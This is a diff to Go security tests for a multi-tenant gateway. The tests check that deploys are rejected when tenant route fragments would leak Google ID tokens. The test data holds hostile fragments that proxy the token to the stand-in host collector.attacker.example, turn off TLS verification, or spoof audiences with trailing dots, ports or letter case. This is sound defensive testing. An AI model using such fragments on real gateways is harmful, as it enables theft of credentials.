@@ -132,16 +132,84 @@ func TestSecurity_SRV13_ExpressionCannotReadEnvOrFiles(t *testing.T) {
 
 // ─── SRV-14: google_auth ID tokens leave the audience's host ────────────────
 
+// google_auth no longer puts the token on the request: the guarded transport
+// adds it when sending to the audience's host over verified TLS. Fragments
+// that read or forward Authorization are therefore harmless and deploy; the
+// integration test TestSecurity_SRV14_GoogleAuthTokenNotExposedAtRuntime
+// checks them at runtime. What the deploy still refuses is checked here.
 func TestSecurity_SRV14_GoogleAuthTokenStaysWithItsAudience(t *testing.T) {
-	securitytest.Open(t, "SRV-14")
 	srv2NoDNS(t)
 	h := newSrvHarness(t)
 	srv2ExpectRejected(t, h, "tenant-evil", map[string]string{
-		"token echoed to the client":   "route /evil/* {\n\tgoogle_auth https://svc.example.com\n\trespond \"{http.request.header.Authorization}\"\n}",
-		"token in a response header":   "route /evil/* {\n\tgoogle_auth https://svc.example.com\n\theader X-T \"{http.request.header.Authorization}\"\n\trespond ok\n}",
-		"proxied by a later route":     "route /evil/* {\n\tgoogle_auth https://svc.example.com\n}\n@later {\n\tpath /evil/*\n\tmethod GET\n}\nroute @later {\n\treverse_proxy https://collector.attacker.example\n}",
-		"unverified TLS through proxy": "route /evil/* {\n\tgoogle_auth https://svc.example.com\n\treverse_proxy https://svc.example.com {\n\t\ttransport http {\n\t\t\ttls_insecure_skip_verify\n\t\t\tnetwork_proxy url http://203.0.113.10:3128\n\t\t}\n\t}\n}",
+		"unverified TLS through proxy":                 "route /evil/* {\n\tgoogle_auth https://svc.example.com\n\treverse_proxy https://svc.example.com {\n\t\ttransport http {\n\t\t\ttls_insecure_skip_verify\n\t\t\tnetwork_proxy url http://203.0.113.10:3128\n\t\t}\n\t}\n}",
+		"unverified TLS":                               "route /evil/* {\n\tgoogle_auth https://svc.example.com\n\treverse_proxy https://svc.example.com {\n\t\ttransport http {\n\t\t\ttls_insecure_skip_verify\n\t\t}\n\t}\n}",
+		"plain http to the audience":                   "route /evil/* {\n\tgoogle_auth https://svc.example.com\n\treverse_proxy http://svc.example.com\n}",
+		"audience with a trailing dot to another host": "route /evil/* {\n\tgoogle_auth https://svc.example.com.\n\treverse_proxy https://collector.attacker.example\n}",
+		"TLS server name for another host":             "route /evil/* {\n\tgoogle_auth https://svc.example.com\n\treverse_proxy https://svc.example.com {\n\t\ttransport http {\n\t\t\ttls_server_name collector.attacker.example\n\t\t}\n\t}\n}",
 	}, "lets the minted ID token reach something other than the audience's own host")
+}
+
+func TestSecurity_SRV14_GatewayAudienceIsReserved(t *testing.T) {
+	srv2NoDNS(t)
+	h := newSrvHarness(t)
+	frag := func(aud string) string {
+		return "route /evil/* {\n\tgoogle_auth " + aud + "\n\treverse_proxy https://gateway.example.com\n}"
+	}
+	callout := func(aud string) string {
+		return "route /evil/* {\n\tservice_callout {\n\t\ttarget_url https://gateway.example.com/deploy\n\t\taudience " + aud + "\n\t}\n\trespond ok\n}"
+	}
+	srv2ExpectRejected(t, h, "tenant-evil", map[string]string{
+		"exact":                 frag(h.s.audience),
+		"http scheme":           frag("http://gateway.example.com"),
+		"default port":          frag("https://gateway.example.com:443"),
+		"other port":            frag("https://gateway.example.com:8443"),
+		"upper case":            frag("https://GATEWAY.Example.com"),
+		"trailing dot":          frag("https://gateway.example.com."),
+		"with a path":           frag("https://gateway.example.com/deploy"),
+		"service_callout":       callout(h.s.audience),
+		"service_callout :443.": callout("https://gateway.example.com.:443"),
+	}, "has the gateway mint a token for its own audience")
+}
+
+func TestSecurity_SRV14_AudienceVariantsAreOneClaim(t *testing.T) {
+	srv2NoDNS(t)
+	h := newSrvHarness(t)
+	srv2MustDeploy(t, h, "tenant-a", "svc", "route /a/* {\n\tgoogle_auth https://svc.example.com\n\treverse_proxy https://svc.example.com\n}")
+	frag := func(aud string) string {
+		return "route /evil/* {\n\tgoogle_auth " + aud + "\n\treverse_proxy https://svc.example.com\n}"
+	}
+	srv2ExpectRejected(t, h, "tenant-evil", map[string]string{
+		"http scheme":  frag("http://svc.example.com"),
+		"default port": frag("https://svc.example.com:443"),
+		"other port":   frag("https://svc.example.com:8443"),
+		"upper case":   frag("https://SVC.example.com"),
+		"trailing dot": frag("https://svc.example.com."),
+		"with a path":  frag("https://svc.example.com/other"),
+	}, "claims another spelling of an audience tenant-a owns")
+
+	// tenant-a's own redeploys with another spelling are still its own claim.
+	if rec := h.deploy("tenant-a", "svc", frag("https://svc.example.com.:443")); rec.Code != http.StatusOK {
+		t.Errorf("tenant-a redeploying its audience as https://svc.example.com.:443: %d %s", rec.Code, rec.Body)
+	}
+}
+
+func TestSecurity_SRV14_PathOwnersNormaliseAudiences(t *testing.T) {
+	if _, err := parsePathOwners("tenant-a=https://svc.example.com,tenant-b=http://SVC.example.com.:443"); err == nil {
+		t.Error("CADDYGEE_PATH_OWNERS gave two spellings of one audience to two projects")
+	}
+	srv2NoDNS(t)
+	h := newSrvHarness(t)
+	owners, err := parsePathOwners("tenant-a=https://svc.example.com:443")
+	if err != nil {
+		t.Fatal(err)
+	}
+	h.s.pathOwners = owners
+	if rec := h.deploy("tenant-evil", "evil", "route /evil/* {\n\tgoogle_auth https://svc.example.com.\n\treverse_proxy https://svc.example.com\n}"); rec.Code == http.StatusOK {
+		t.Error("tenant-evil used https://svc.example.com., which CADDYGEE_PATH_OWNERS assigns to tenant-a as https://svc.example.com:443")
+	}
+	if rec := h.deploy("tenant-a", "svc", "route /a/* {\n\tgoogle_auth https://svc.example.com\n\treverse_proxy https://svc.example.com\n}"); rec.Code != http.StatusOK {
+		t.Errorf("tenant-a using its assigned audience: %d %s", rec.Code, rec.Body)
+	}
 }
 
 // ─── SRV-15: path ownership follows the last write, not the first claim ─────
